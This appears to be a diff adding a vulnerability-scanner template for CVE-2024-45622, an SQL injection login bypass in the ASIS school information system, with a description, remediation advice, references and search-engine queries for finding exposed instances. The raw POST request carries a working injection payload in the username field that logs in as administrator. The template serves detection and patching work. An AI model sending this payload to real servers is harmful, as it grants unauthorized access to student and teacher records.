@@ -1,0 +1,65 @@
+id: asis-ci3-sqli-auth-bypass
+
+info:
+  name: ASIS (Aplikasi Sistem Sekolah) 3.0.0 < 3.2.0 - SQL Injection Authentication Bypass
+  author: checkgue
+  severity: critical
+  description: |
+    ASIS (Aplikasi Sistem Sekolah) 3.0.0 through 3.2.0 is built on CodeIgniter 3 and passes the
+    `username` parameter of the administrator login form at /asispanel/login/cek directly into a
+    SQL query. An unauthenticated attacker can supply a payload such as `admin'#` together with
+    any password, comment out the password comparison, and be logged in as administrator.
+  impact: |
+    An attacker gains full administrative access to the school information system without valid
+    credentials, exposing student, teacher and academic data and allowing modification of records.
+  remediation: |
+    Upgrade ASIS to a version later than 3.2.0. In the meantime, use query bindings instead of
+    string concatenation in the login model and reject single quotes and SQL comment sequences
+    (`#`, `--`, `/*`) in the `username` field.
+  reference:
+    - https://github.com/atoz-chevara/cve/blob/main/2024/ASIS_AplikasiSistemSekolah_Using_CodeIgniter3-SQL_Injection_Authentication_Bypass.md
+    - https://nvd.nist.gov/vuln/detail/CVE-2024-45622
+    - https://www.cve.org/CVERecord?id=CVE-2024-45622
+    - https://github.com/advisories/GHSA-8hxv-6g4p-2w59
+    - https://packetstormsecurity.com/files/181355/ASIS-3.2.0-SQL-Injection.html
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+    cvss-score: 9.8
+    cve-id: CVE-2024-45622
+    cwe-id: CWE-89
+    cpe: cpe:2.3:a:asis:asis:*:*:*:*:*:*:*:*
+  metadata:
+    verified: false
+    max-request: 1
+    vendor: asis
+    product: asis
+    google-query: '"ASIS | Aplikasi Sistem Sekolah"'
+    shodan-query: http.title:"ASIS | Aplikasi Sistem Sekolah"
+  tags: cve,cve2024,asis,sqli,auth-bypass,codeigniter,vuln
+
+variables:
+  password: "{{rand_base(10)}}"
+
+http:
+  - raw:
+      - |
+        POST /asispanel/login/cek HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+
+        username=%27+or+0%3D0+%23%23&password={{password}}&submit=&submit=
+
+    redirects: false
+
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 302
+          - 303
+
+      - type: word
+        part: header
+        case-insensitive: true
+        words:
+          - 'asispanel/home'
